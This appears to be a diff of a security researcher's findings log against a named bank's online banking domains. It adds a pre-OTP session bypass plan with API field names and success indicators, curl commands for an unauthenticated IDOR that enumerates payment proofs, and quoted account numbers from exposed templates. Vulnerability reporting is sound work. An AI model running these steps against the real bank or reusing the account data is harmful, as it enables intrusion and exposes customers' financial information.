@@ -2,7 +2,7 @@
 **Engagement**: Bank of Khartoum (`bankofkhartoum.com` + `bok-sd.com`)  
 **Date**: 2026-12-13  
 **Handle**: goodgoodnobad  
-**Status**: ACTIVE — 11 findings documented  
+**Status**: ACTIVE — 13 findings documented  
 
 ---
 
@@ -245,6 +245,90 @@ Both session cookies lack the `Secure` attribute, allowing interception over HTT
 - Port 20443: Face liveness service
 
 **CIB corporate API is on port 443** (standard), making it accessible and exploitable.
+
+---
+
+## FINDING-BOK-014 (HIGH): CIB Pre-OTP Session Assignment — Potential OTP Bypass
+
+**Target**: `https://ib.bok-sd.com/mfmbs/mbintf/ina/processibsrequest.jsp` (CIB `SERVICE_AUTH`)
+
+**Discovery**: Analysis of CIB Angular bundle (`cib_chunk_112.32ed54c9b13ae8aa.js`) revealed the authentication flow:
+
+```
+Phase 1 — SERVICE_AUTH (UID + PWD + corpID):
+  Response: SessionID assigned BEFORE OTP verification
+  → storehouseAdapterService.sessionId = n.SessionID  ← set immediately
+
+Phase 2 — OTP dialog opens (client-side only)
+
+Phase 3 — LOGIN_OTP_VALIDATIONIB (UID + PWD + corpID + otp):
+  Uses SessionID from Phase 1 as ReqSessionID
+  → Returns CustInfo with full customer profile
+```
+
+**Attack Vector**: After valid Phase 1 (`SERVICE_AUTH`), the backend assigns a `SessionID` before OTP verification completes. If the backend enforces session authorization at the data service level only after `LOGIN_OTP_VALIDATIONIB`, an attacker who obtains valid credentials but lacks the OTP can potentially:
+1. Obtain `SessionID` from `SERVICE_AUTH` response
+2. Skip Phase 3 (OTP validation)
+3. Use the pre-OTP `SessionID` directly with `BANKAK_BAL_ENQ`, `BANKAK_MY_PROFILE`, etc.
+
+**CIB Login Fields** (from source code):
+- `UID` = userId
+- `PWD` = password  
+- `corpID` = corporate company ID
+- `ReqAPIV` = "1.2" (CIB-specific, different from RIB's "4.42")
+- `ReqSourceID` = "P352701804001520"
+
+**Success Indicators**:
+- `SERVICE_AUTH` success: `statuscodep` ≠ "98" AND `SessionID` ≠ "0"
+- `LOGIN_OTP_VALIDATIONIB` success: returns `CustInfo` JSON with `statusCode: "00"`
+- `PwdTobeChanged: "Y"` → forces password change on first login
+
+---
+
+## FINDING-BOK-012 (HIGH): Unauthenticated IDOR on Proof of Payment Documents
+
+**Target**: `https://ib.bok-sd.com/mfmbs/ibok/pop?id=<integer>`
+
+**Evidence**:
+```bash
+curl "https://ib.bok-sd.com/mfmbs/ibok/pop?id=1"
+# Response: HTTP 200
+# Content-Type: application/pdf
+# Content-Disposition: attachment; filename=iBOKProofOfPayment1.pdf
+# (No authentication required)
+
+# ID-based filename pattern confirmed:
+# id=1    → filename=iBOKProofOfPayment1.pdf
+# id=100  → filename=iBOKProofOfPayment100.pdf
+# id=1000 → filename=iBOKProofOfPayment1000.pdf
+```
+
+**Impact**: The proof of payment endpoint serves documents by sequential integer ID without any authentication check. When a transaction proof document exists for a given ID, any unauthenticated attacker can access it. The sequential numbering allows full enumeration. The filename is dynamically generated from the ID, confirming the IDOR pattern.
+
+Currently responding with empty PDF stubs (15 bytes) for tested IDs — once the system has real transactions populated, all payment proof documents would be retrievable by external attackers.
+
+---
+
+## FINDING-BOK-013 (MEDIUM): Bulk Payment Template Files Publicly Accessible
+
+**Target**: 
+- `https://ib.bok-sd.com/mfmbs/BulkPaymentOtherBankSample.xlsx` (10,606 bytes, Last-Modified: April 2024)
+- `https://ib.bok-sd.com/mfmbs/BulkPaymentSameBankSample.xlsx` (12,589 bytes, Last-Modified: November 2024)
+
+**Evidence**:
+```bash
+curl -I "https://ib.bok-sd.com/mfmbs/BulkPaymentOtherBankSample.xlsx"
+# HTTP/1.1 200 OK (no authentication required)
+
+# File contents include:
+# Same-bank: Account 0033117033230001 (David), 0033117022310001 (John)
+# Other-bank: Account 0162063600001 (Edmund), Bank Code CONKKENAXXX
+```
+
+**Impact**: Bulk payment template files served without authentication, exposing:
+1. BoK account number format (16-digit: `003311703xxxxxxxx`)
+2. Sample beneficiary names and account numbers (possibly real accounts used as examples)
+3. External bank SWIFT code: `CONKKENAXXX` (Commercial Bank of Ethiopia, Kenya Branch?)
 
 ---
 
